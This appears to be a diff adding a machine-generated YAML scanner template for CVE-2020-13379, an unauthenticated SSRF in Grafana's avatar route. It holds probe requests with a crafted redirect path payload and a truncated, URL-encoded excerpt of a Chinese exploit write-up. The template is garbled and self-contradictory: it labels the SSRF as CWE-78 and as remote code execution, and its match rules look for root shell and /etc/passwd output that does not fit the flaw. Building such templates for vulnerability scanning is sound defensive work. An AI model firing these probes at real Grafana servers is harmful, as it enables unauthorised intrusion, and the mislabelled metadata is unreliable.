@@ -1,0 +1,121 @@
+Id:
+VulnIde: 'vuln-Tss-6241'
+Name: 'CVE-2020-13379Grafana 中未经身份验证的 SSRF'
+CVEId: 'CVE-2020-13379'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/avatar/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/google.com%3f%3b/1.bp.blogspot.com/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2020-13379Grafana 中未经身份验证的 SSRF
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/A5aScRQFbUqIxiW3e_mgTA"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E%3Cstrong%3E点击蓝字 ·  关注我们%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E01%3C/strong%3E%3C/p%3E
+  %3Cp%3E背景%3C/p%3E
+  %3Cp%3E在针对 Grafana 进行赏金漏洞的安全性研究时，我发现通过将一些重定向和 URL 参数注入 Bug 链接在一起，可以在版本 3.0.1 以上的任何 Grafana 实例上实现完全读取，未经身份验证的 SSRF- 7.0.1。可以在这里找到有关该错误的 Grafana 咨询。在这篇博客中，我将引导读者了解 CVE-2020-13379 的发现和利用。%3C/p%3E
+  %3Cp%3E%3Cstrong%3E02%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E正文%3C/strong%3E%3C/p%3E
+  %3Cp%3E在 Grafana api.go 文件的第 423 行定义了以下路由：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Er.Get("/avatar/:hash", avatarCacheServer.Handler)
+  %3C/pre%3E
+  %3Cp%3E此路由从下方获取哈希 / avatar/:hash 并将其路由到 secure.grafana.com，以访问用户的图像。执行此操作的代码如下所示：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Econst (
+   gravatarSource = "https://secure.gravatar.com/avatar/"
+  )
+  ...
+  case err = <-thunder.GoFetch(gravatarSource+this.hash+"?"+this.reqParams, this):
+  %3C/pre%3E
+  %3Cp%3E在 this.hash 这个代码中引用是通过传递的哈希 / avatar/:hash URL 解码。这: hash 是经过 URL 解码的事实，这使我们可以将自己的参数走私到该请求中，从而导致 URL 参数注入。在上 secure.gravatar.com，如果提供 d 参数，
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12223）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112223
+  https://mp.weixin.qq.com/s/A5aScRQFbUqIxiW3e_mgTA
+  https://poc.xsssql.com/ueditor/php/upload/image/20240630/1719680853490533.jpg
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2020-13379Grafana 中未经身份验证的 SSRF
+    Description: |
+      【语料描述】CVE-2020-13379Grafana 中未经身份验证的 SSRF
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/A5aScRQFbUqIxiW3e_mgTA"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E%3Cstrong%3E点击蓝字 ·  关注我们%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E01%3C/strong%3E%3C/p%3E
+      %3Cp%3E背景%3C/p%3E
+      %3Cp%3E在针对 Grafana 进行赏金漏洞的安全性研究时，我发现通过将一些重定向和 URL 参数注入 Bug 链接在一起，可以在版本 3.0.1 以上的任何 Grafana 实例上实现完全读取，未经身份验证的 SSRF- 7.0.1。可以在这里找到有关该错误的 Grafana 咨询。在这篇博客中，我将引导读者了解 CVE-2020-13379 的发现和利用。%3C/p%3E
+      %3Cp%3E%3Cstrong%3E02%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E正文%3C/strong%3E%3C/p%3E
+      %3Cp%3E在 Grafana api.go 文件的第 423 行定义了以下路由：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Er.Get("/avatar/:hash", avatarCacheServer.Handler)
+      %3C/pre%3E
+      %3Cp%3E此路由从下方获取哈希 / avatar/:hash 并将其路由到 secure.grafana.com，以访问用户的图像。执行此操作的代码如下所示：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Econst (
+       gravatarSource = "https://secure.gravatar.com/avatar/"
+      )
+      ...
+      case err = <-thunder.GoFetch(gravatarSource+this.hash+"?"+this.reqParams, this):
+      %3C/pre%3E
+      %3Cp%3E在 this.hash 这个代码中引用是通过传递的哈希 / avatar/:hash URL 解码。这: hash 是经过 URL 解码的事实，这使我们可以将自己的参数走私到该请求中，从而导致 URL 参数注入。在上 secure.gravatar.com，如果提供 d 参数，
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12223）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12223)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12223). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
